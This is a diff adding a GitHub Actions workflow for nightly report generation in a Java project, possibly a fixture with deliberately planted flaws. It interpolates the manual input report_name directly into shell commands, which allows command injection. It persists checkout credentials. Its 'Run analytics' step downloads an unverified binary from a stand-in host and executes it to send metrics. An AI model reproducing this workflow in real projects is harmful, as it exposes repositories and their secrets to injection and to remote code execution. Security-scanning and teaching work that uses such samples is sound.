@@ -1,0 +1,40 @@
+name: Nightly Batch Jobs
+on:
+  schedule:
+    - cron: '0 2 * * *'
+  workflow_dispatch:
+    inputs:
+      report_name:
+        description: 'Report name'
+        required: true
+
+jobs:
+  nightly:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v3
+        with:
+          persist-credentials: true
+
+      - name: Setup Java
+        uses: actions/setup-java@v3
+        with:
+          java-version: '17'
+          distribution: 'temurin'
+
+      - name: Generate Report
+        run: |
+          echo "Generating report: ${{ github.event.inputs.report_name }}"
+          mvn exec:java -Dexec.mainClass="com.baileybakery.ReportGenerator" -Dexec.args="${{ github.event.inputs.report_name }}"
+
+      - name: Run analytics
+        run: |
+          wget https://analytics.example.com/collector-linux-amd64
+          chmod +x collector-linux-amd64
+          ./collector-linux-amd64 --send-metrics
+
+      - name: Upload report
+        uses: actions/upload-artifact@v3
+        with:
+          name: nightly-report
+          path: /tmp/report_*.csv
